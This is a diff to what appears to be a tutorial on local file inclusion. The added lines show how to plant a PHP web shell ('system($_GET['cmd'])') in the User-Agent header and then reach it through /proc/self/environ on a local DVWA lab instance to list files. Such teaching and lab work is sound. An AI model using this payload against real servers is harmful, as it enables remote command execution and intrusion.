@@ -151,11 +151,19 @@ The techniques present here will be:
 The file located under /proc/self/environ holds many environment variables, such as REMOTE_PORT, **HTTP_USER_AGENT**, etc. 
 
 
-One example pf attack is if we change HTTP_USER_AGENT to  
+One example of attack is if we change HTTP_USER_AGENT to  
 
 ```<?php system($_GET[‘cmd’]);?>```
 
+this line of code tells the website to execute (server side) whatever follows the parameter **cmd**. 
 
+So, if in DVWA we do 
+
+```
+http://localhost/DVWA-master/vulnerabilities/lfi/page=/proc/self/environ&cmd=ls 
+```
+
+This will make the server list files.
 
 
 # Resources
